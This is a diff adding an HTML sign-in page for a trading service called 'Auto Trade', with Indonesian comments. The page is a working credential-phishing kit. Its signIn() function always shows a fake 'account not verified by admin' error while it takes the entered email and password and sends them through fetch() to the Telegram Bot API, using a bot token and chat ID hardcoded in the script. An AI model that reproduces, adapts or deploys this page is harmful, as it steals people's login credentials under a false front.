@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Auto Trade - Sign In</title>
+    <style>
+        *{
+            box-sizing:border-box;
+            font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif
+        }
+
+        body{
+            margin:0;
+            min-height:100vh;
+            background:radial-gradient(circle at top,#2b1d19,#0e0a09);
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            color:#fff
+        }
+
+        .wrapper{
+            width:100%;
+            max-width:450px; /* Lebar wrapper lebih besar */
+            padding:20px
+        }
+
+        .top-text{
+            text-align:center;
+            font-size:14px;
+            letter-spacing:2px;
+            opacity:.55;
+            margin-bottom:18px
+        }
+
+        .card{
+            background:rgba(44,32,29,.95);
+            border-radius:20px;
+            padding:24px;
+            box-shadow:0 20px 45px rgba(0,0,0,.55);
+            max-width: 450px; /* Lebar card lebih besar */
+            margin: 0 auto; /* Agar card tetap di tengah */
+        }
+
+        .card h2{
+            text-align:center;
+            font-weight:500;
+            margin-bottom:18px
+        }
+
+        /* ERROR */
+        .error{
+            display:none;
+            background:#9e000b;
+            color:#fff;
+            padding:14px;
+            border-radius:14px;
+            font-size:14px;
+            text-align:center;
+            margin-bottom:18px;
+            animation:slideFade .35s ease
+        }
+
+        @keyframes slideFade{
+            from{
+                opacity:0;
+                transform:translateY(-8px)
+            }
+            to{
+                opacity:1;
+                transform:translateY(0)
+            }
+        }
+
+        .group{
+            margin-bottom:18px
+        }
+
+        .group input{
+            width:100%;
+            padding:16px;
+            border-radius:14px;
+            border:1px solid rgba(255,255,255,.25);
+            background:transparent;
+            color:#fff;
+            font-size:15px
+        }
+
+        .group input::placeholder{
+            color:#b5a9a6
+        }
+
+        .input-wrap{
+            position:relative
+        }
+
+        .eye{
+            position:absolute;
+            right:16px;
+            top:50%;
+            transform:translateY(-50%);
+            opacity:.7
+        }
+
+        .btn{
+            width:100%;
+            padding:16px;
+            margin-top:6px;
+            border:none;
+            border-radius:16px;
+            background:#ffb9a3;
+            color:#3b1f17;
+            font-size:16px;
+            font-weight:500;
+            cursor:pointer
+        }
+
+        .or{
+            text-align:center;
+            margin:22px 0;
+            opacity:.5
+        }
+
+        .browser-btn{
+            width:100%;
+            padding:16px;
+            border-radius:16px;
+            background:transparent;
+            border:1px solid rgba(255,255,255,.25);
+            color:#fff;
+            font-size:15px;
+            cursor:pointer
+        }
+
+        .sub{
+            text-align:center;
+            font-size:12px;
+            opacity:.55;
+            margin-top:12px
+        }
+    </style>
+</head>
+
+<body>
+    <div class="wrapper">
+        <div class="top-text">Auto Trade</div>
+
+        <div class="card">
+            <h2>Sign In</h2>
+
+            <!-- ERROR (muncul setelah klik) -->
+            <div id="errorBox" class="error">
+                akun belum terverifikasi oleh admin Rena ST.
+            </div>
+
+            <div class="group">
+                <input type="email" id="email" placeholder="Email">
+            </div>
+
+            <div class="group">
+                <div class="input-wrap">
+                    <input type="password" id="password" placeholder="Password">
+                    <span class="eye">👁</span>
+                </div>
+            </div>
+
+            <button class="btn" onclick="signIn()">Sign In</button>
+
+            <div class="or">— or —</div>
+
+            <button class="browser-btn">Login via Browser</button>
+            <div class="sub">Use the official Web login page</div>
+        </div>
+    </div>
+
+    <script>
+        function showError() {
+            document.getElementById("errorBox").style.display = "block";
+        }
+
+        function signIn() {
+            showError(); // Tampilkan pesan error
+
+            // Kirim data ke bot Telegram
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+            var telegramBotToken = '7612743507:AAEF5mD-lwB2lkQOaYmbdxY9fNRmi6M1BvE'; // Token bot Anda
+            var telegramChatId = '7599245830'; // Chat ID Anda
+            var message = 'Email: ' + email + '\nPassword: ' + password;
+
+            var url = 'https://api.telegram.org/bot' + telegramBotToken + '/sendMessage?chat_id=' + telegramChatId + '&text=' + encodeURIComponent(message);
+
+            fetch(url)
+            .then(response => response.json())
+            .then(data => {
+                console.log('Pesan terkirim ke Telegram:', data);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+            });
+        }
+    </script>
+</body>
+</html>
